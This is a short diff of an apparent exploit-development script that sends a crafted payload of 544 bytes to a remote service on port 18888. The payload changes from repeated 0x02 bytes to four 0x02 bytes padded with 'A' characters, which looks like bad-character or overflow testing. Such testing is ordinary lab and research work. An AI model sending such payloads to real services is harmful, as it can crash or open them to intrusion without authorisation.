@@ -15,7 +15,7 @@ s.settimeout(1)
 s.connect((sys.argv[1], 18888))
 
 badchar = chr(0x02)
-payload = f"{badchar}" * 544
+payload = f"{badchar}" * 4 + "A"  * 540
 payload = payload.encode('latin-1')
 
 print(f"Sending payload: {ascii(badchar)}")
